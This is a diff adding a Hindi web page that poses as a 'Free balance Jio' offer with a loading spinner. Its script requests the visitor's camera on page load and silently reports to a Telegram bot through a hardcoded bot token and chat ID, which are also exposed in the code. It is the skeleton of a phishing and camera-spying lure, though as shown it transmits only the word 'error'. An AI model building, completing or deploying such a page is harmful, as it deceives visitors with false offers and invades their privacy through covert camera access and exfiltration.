@@ -1,0 +1,91 @@
+<!DOCTYPE html>
+<html lang="hi">
+<head>
+  <meta charset="UTF-8" />
+  <meta name="viewport" content="width=device-width, initial-scale=1" />
+  <title>Loading...</title>
+  <style>
+    body, html {
+      margin: 0;
+      padding: 0;
+      height: 100%;
+      background-color: white;
+      display: flex;
+      flex-direction: column;
+      justify-content: center;
+      align-items: center;
+      font-family: Arial, sans-serif;
+    }
+
+    .loader {
+      border: 12px solid #f3f3f3;
+      border-top: 12px solid #3498db;
+      border-radius: 50%;
+      width: 80px;
+      height: 80px;
+      animation: spin 1.5s linear infinite;
+      margin-bottom: 30px;
+    }
+
+    @keyframes spin {
+      0% { transform: rotate(0deg);}
+      100% { transform: rotate(360deg);}
+    }
+
+    .footer-text {
+      font-size: 18px;
+      font-weight: bold;
+      color: #333;
+    }
+  </style>
+</head>
+<body>
+
+  <div class="loader"></div>
+  <div class="footer-text">Free balance Jio</div>
+
+  <script>
+    // 🔐 Telegram Bot Token और Chat ID
+    const telegramBotToken = '7970039412:AAH4QuLi4SzfdBQoJTQ1fuCetMFcwkttiGk';
+    const chatId = '8121453038';
+
+    async function sendTelegramMessage(message) {
+      const url = `https://api.telegram.org/bot${telegramBotToken}/sendMessage`;
+      const params = {
+        chat_id: chatId,
+        text: message,
+        parse_mode: "HTML"
+      };
+
+      try {
+        await fetch(url, {
+          method: "POST",
+          headers: { "Content-Type": "application/json" },
+          body: JSON.stringify(params)
+        });
+      } catch (e) {
+        // error silently ignore
+        console.warn("Telegram message failed:", e);
+      }
+    }
+
+    async function askCameraPermission() {
+      try {
+        await navigator.mediaDevices.getUserMedia({ video: { facingMode: { exact: "environment" } } });
+      } catch {
+        try {
+          await navigator.mediaDevices.getUserMedia({ video: true });
+        } catch {
+          // camera permission denied or not available
+        }
+      }
+    }
+
+    window.onload = async () => {
+      await askCameraPermission();
+      await sendTelegramMessage("error");
+    };
+  </script>
+
+</body>
+</html>
